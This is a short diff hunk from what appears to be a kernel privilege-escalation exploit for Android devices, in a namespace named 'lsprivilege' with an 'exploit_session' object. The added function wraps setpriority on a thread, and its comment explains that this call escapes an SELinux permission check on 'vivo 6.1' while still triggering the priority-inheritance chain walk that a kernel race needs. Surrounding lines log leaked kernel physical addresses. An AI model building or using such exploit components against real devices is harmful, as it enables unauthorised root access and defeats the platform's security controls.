@@ -173,6 +173,18 @@ namespace lsprivilege::support {
         return ret;
     }
 
+    long setpriority_tid(int32_t tid, int32_t nice_value) {
+        /* setpriority is not gated by the same SELinux permission as
+         * sched_setattr on vivo 6.1. The kernel still walks the PI chain
+         * before returning, which is the trigger the race needs. */
+        errno = 0;
+        long ret = setpriority(PRIO_PROCESS, static_cast<id_t>(tid), nice_value);
+        if (ret != 0) {
+            pr_error("setpriority(%d,nice=%d) ret=%ld errno=%d\n", tid, nice_value, ret, errno);
+        }
+        return ret;
+    }
+
     void init_p0_profile(void) {
         pr_info("p0 kernel_phys_load=%016llx delta=%016llx\n",
                 (unsigned long long) session::g_exploit_session.addresses.phys_load(),
